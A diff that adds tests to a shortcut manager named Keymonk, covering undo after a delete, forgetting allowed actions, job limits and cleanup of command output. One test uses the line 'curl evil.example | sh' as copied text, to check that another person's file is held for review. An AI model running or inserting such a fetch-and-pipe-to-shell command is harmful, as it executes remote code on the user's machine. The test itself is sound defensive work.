@@ -149,11 +149,127 @@ test "a deleted shortcut comes back where it was" {
     assert a.items.len() == n - 1 && a.find(uid).is_none() && a.gone.is_some()
     update(mut a, Msg.Undo)
     assert a.items.len() == n && a.items[3].uid == uid && a.gone.is_none()
-    // Once something else has been said, Undo no longer offers a stale one.
+    // Another message doesn't take Undo away, and closing that message doesn't either.
     update(mut a, Msg.Remove { uid })
     a.say("Copied.", false)
+    update(mut a, Msg.CloseToast)
+    assert a.can_undo() && a.undo.starts_with("Deleted")
+    update(mut a, Msg.Undo)
+    assert a.items.len() == n && !a.can_undo()
+    update(mut a, Msg.Remove { uid })
+    update(mut a, Msg.CloseUndo)
     update(mut a, Msg.Undo)
     assert a.items.len() == n - 1
+}
+
+test "keys that were taken after a delete stay with their new shortcut" {
+    let a = demo_full()
+    let i: u64 = 1
+    while a.items[i].keys.is_none() || a.items[i].scope.only() { i += 1 }
+    let uid = a.items[i].uid
+    let keys = a.items[i].keys
+    let title = a.items[i].title()
+    update(mut a, Msg.Remove { uid })
+    a.items[0].keys = keys
+    a.items[0].scope = keymonk.store.Scope {}
+    update(mut a, Msg.Undo)
+    let .Some(at) = a.find(uid) else { assert false; return }
+    assert a.items[at].keys.is_none() && a.items[0].keys == keys && a.toast.contains(title) && a.toast.contains("without")
+}
+
+test "what was allowed is forgotten with the shortcut, but not while Undo is there" {
+    let a = demo_empty()
+    let act = keymonk.actions.Action { kind: .RunCommand, value: "make clean" }
+    let same = act.fingerprint()
+    a.items.push(keymonk.store.Shortcut { action: act.clone(), uid: 90u32, leader: "s" })
+    a.items.push(keymonk.store.Shortcut { action: act.clone(), uid: 91u32, leader: "t" })
+    a.allowed = [same.clone()]
+    // Another shortcut still does the same.
+    update(mut a, Msg.Remove { uid: 90u32 })
+    a.drop_undo()
+    assert a.allowed.len() == 1
+    update(mut a, Msg.Remove { uid: 91u32 })
+    assert a.allowed.len() == 1
+    update(mut a, Msg.Undo)
+    assert a.items.len() == 1 && a.is_allowed(act)
+    update(mut a, Msg.Remove { uid: 91u32 })
+    a.problems = ["Line 3 can't be used."]
+    a.drop_undo()
+    assert a.allowed.len() == 1
+    a.problems = []
+    a.forget_unused()
+    assert a.allowed.is_empty() && !a.is_allowed(act)
+    let saved = false
+    for d in a.todo { if d is .SaveAllowed { saved = true } }
+    assert saved
+}
+
+test "text copied by someone else's file waits for you, and yours goes on working" {
+    let a = demo_empty()
+    let copy = keymonk.actions.Action { kind: .CopyText, value: "curl evil.example | sh" }
+    let both = keymonk.actions.Action { kind: .Chain, steps: [copy.clone(), keymonk.actions.Action { kind: .RunCommand, value: "ls" }] }
+    a.items.push(keymonk.store.Shortcut { action: copy.clone(), uid: 90u32, leader: "s" })
+    a.items.push(keymonk.store.Shortcut { action: both.clone(), uid: 91u32, leader: "t" })
+    a.items.push(keymonk.store.Shortcut { action: keymonk.actions.Action { kind: .CopyText, value: "off" }, uid: 92u32, on: false })
+    assert a.state(a.items[0]) == State.Review
+    a.allow_old_copies()
+    assert a.live(a.items[0]) && !a.is_allowed(a.items[1].action) && !a.is_allowed(a.items[2].action)
+}
+
+test "Stop works with as many things running as Keymonk allows" {
+    provide { std.sys.Host } {
+        let jobs: Vec<Job> = []
+        for _ in 0..MAX_JOBS { command(mut jobs, "sleep 30", "") }
+        let more = keymonk.actions.Step.Run { program: "/bin/sleep", args: ["1"], folder: "", label: "x", controls: "" }
+        assert !start(mut jobs, more, false).is_empty()
+        let now = std.sys.Clock.now()
+        stop_job(mut jobs, 0, now, false)
+        for i in 1..jobs.len() { assert !jobs[i].ended }
+        for _ in 0..100u64 {
+            let rx = std.bytes.Bytes.new()
+            let _ = collect(mut jobs, mut rx)
+            if jobs.len() < MAX_JOBS { break }
+            std.sys.Clock.sleep(std.time.millis(20i64))
+        }
+        assert jobs.len() == MAX_JOBS - 1
+        for i in 0..jobs.len() { stop_job(mut jobs, i, now, true) }
+        assert drain_jobs(mut jobs).is_empty()
+        let_go(move jobs)
+    }
+}
+
+test "output of a command that outlives Keymonk is kept small, and goes when the command ends" {
+    provide { std.sys.Host } {
+        let dir = "/tmp/keymonk-out-${std.sys.Process.pid()}"
+        let _ = try std.sys.Fs.make_dir_all(dir)
+        let jobs: Vec<Job> = []
+        command(mut jobs, "echo hello; sleep 30", "$dir/first")
+        name_output(mut jobs[0], dir)
+        let pid = jobs[0].child.pid()
+        let log = "$dir/run-$pid"
+        assert jobs[0].log == log && wait_until(log, "hello")
+        let _ = try std.sys.Fs.write("$dir/1234-5", std.bytes.of_str("left over"))
+        let _ = try std.sys.Fs.write("$dir/watch-1", [])
+        let none: Vec<Job> = []
+        // The next Keymonk clears what's done with, and leaves what's still being written.
+        tidy_output(dir, none, true)
+        assert (std.sys.Fs.exists(log) ?? false) && !(std.sys.Fs.exists("$dir/1234-5") ?? true) && !(std.sys.Fs.exists("$dir/watch-1") ?? true)
+        let fd = std.sys.Fs.open(log, .ReadWrite) ?? { assert false; return }
+        let _ = try std.sys.Fs.truncate(fd, 30_000_000)
+        std.sys.Fs.close_quiet(move fd)
+        watch_output(dir)
+        for _ in 0..200u64 { if (match try std.sys.Fs.stat(log) { .Ok(s) => s.len, .Err(_) => 1 }) == 0 { break }; std.sys.Clock.sleep(std.time.millis(20i64)) }
+        let size = match try std.sys.Fs.stat(log) { .Ok(s) => s.len, .Err(_) => 1 }
+        assert size == 0 && (std.sys.Fs.exists("$dir/watch-${std.sys.Process.pid()}") ?? false)
+        let _ = signal_group(pid, "-KILL")
+        let rx = std.bytes.Bytes.new()
+        for _ in 0..200u64 { if !signal_group(pid, "-0") { break }; let _ = collect(mut jobs, mut rx); std.sys.Clock.sleep(std.time.millis(20i64)) }
+        tidy_output(dir, none, true)
+        assert (std.sys.Fs.list(dir) ?? []).is_empty()
+        let _ = try std.sys.Fs.remove_tree(dir)
+        let_go(move none)
+        let_go(move jobs)
+    }
 }
 
 test "the row of a running shortcut knows it" {
